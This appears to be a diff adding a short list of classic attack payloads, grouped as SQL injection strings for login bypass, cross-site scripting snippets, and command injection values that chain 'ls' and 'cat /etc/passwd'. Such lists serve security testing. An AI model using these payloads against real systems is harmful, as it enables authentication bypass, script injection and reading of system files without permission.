@@ -1,0 +1,15 @@
+SQL Injection Payloads
+
+' OR '1'='1
+admin' --
+' OR 1=1#
+
+XSS Payloads
+
+<script>alert('XSS')</script>
+<img src=x onerror=alert('XSS')>
+
+Command Injection
+
+; ls
+; cat /etc/passwd
